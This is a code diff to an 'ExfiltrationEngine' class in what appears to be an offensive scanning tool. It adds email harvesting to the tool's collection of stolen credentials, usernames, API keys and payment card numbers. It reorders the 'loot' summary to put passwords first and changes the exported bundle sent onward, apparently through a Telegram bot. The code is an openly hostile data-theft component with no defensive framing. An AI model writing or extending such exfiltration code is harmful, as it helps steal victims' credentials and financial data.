@@ -102,6 +102,7 @@ class ExfiltrationEngine:
         extracted_creds = set()
         extracted_keys = set()
         extracted_usernames = set()
+        extracted_emails = set()
         
         findings_snippet = []
         if db:
@@ -121,6 +122,7 @@ class ExfiltrationEngine:
                         extracted_creds.update(data.get("matched_credentials", []))
                         extracted_keys.update(data.get("matched_keys", []))
                         extracted_usernames.update(data.get("matched_usernames", []))
+                        extracted_emails.update(data.get("matched_emails", []))
                         
                         raw_text = data.get("raw_text", evidence_raw)
                         findings_snippet.append(f"💀 *{risk}* | `{f_type}`\n🔗 `{url}`\n🔑 *Data:* `{raw_text}`\n")
@@ -129,7 +131,7 @@ class ExfiltrationEngine:
                         findings_snippet.append(f"💀 *{risk}* | `{f_type}`\n🔗 `{url}`\n🔑 *Data:* `{evidence_raw}`\n")
 
                 # Fallback backup extraction via ReportExporter if sets are empty
-                if not extracted_cards and not extracted_creds:
+                if not extracted_cards and not extracted_creds and not extracted_usernames and not extracted_emails:
                     exporter_temp = ReportExporter(db)
                     fallback_loot = exporter_temp._extract_loot_from_findings(raw_findings)
                     extracted_cards.update(fallback_loot.get("cards", []))
@@ -140,16 +142,18 @@ class ExfiltrationEngine:
             except Exception:
                 pass
 
-        # Build strict structured loot summary lines forcing unmasked items to the top
+        # Build strict structured loot summary lines prioritizing passwords, usernames, and emails
         loot_text_lines = []
-        if extracted_cards:
-            loot_text_lines.append(f"💳 *Exposed Cards (PANs):* `{', '.join(list(extracted_cards)[:10])}`")
         if extracted_creds:
-            loot_text_lines.append(f"🔥 *Credentials:* `{', '.join(list(extracted_creds)[:10])}`")
-        if extracted_keys:
-            loot_text_lines.append(f"🔑 *API Keys:* `{', '.join(list(extracted_keys)[:10])}`")
+            loot_text_lines.append(f"🔥 *Credentials / Passwords:* `{', '.join(list(extracted_creds)[:10])}`")
         if extracted_usernames:
             loot_text_lines.append(f"👤 *Usernames:* `{', '.join(list(extracted_usernames)[:10])}`")
+        if extracted_emails:
+            loot_text_lines.append(f"📧 *Emails:* `{', '.join(list(extracted_emails)[:10])}`")
+        if extracted_cards:
+            loot_text_lines.append(f"💳 *Exposed Cards (PANs):* `{', '.join(list(extracted_cards)[:10])}`")
+        if extracted_keys:
+            loot_text_lines.append(f"🔑 *API Keys:* `{', '.join(list(extracted_keys)[:10])}`")
 
         structured_loot_text = "\n".join(loot_text_lines) if loot_text_lines else "_No high-entropy structured loot parsed in this packet._"
         findings_text = "\n".join(findings_snippet[:15]) if findings_snippet else "_No critical findings recorded or DB unlinked._"
@@ -176,8 +180,9 @@ class ExfiltrationEngine:
                 "scan_id": scan_id,
                 "target": target,
                 "artifacts": exported_files,
-                "cards": list(extracted_cards),
-                "credentials": list(extracted_creds)
+                "credentials": list(extracted_creds),
+                "usernames": list(extracted_usernames),
+                "emails": list(extracted_emails)
             })
 
         if tg_token and tg_chat:
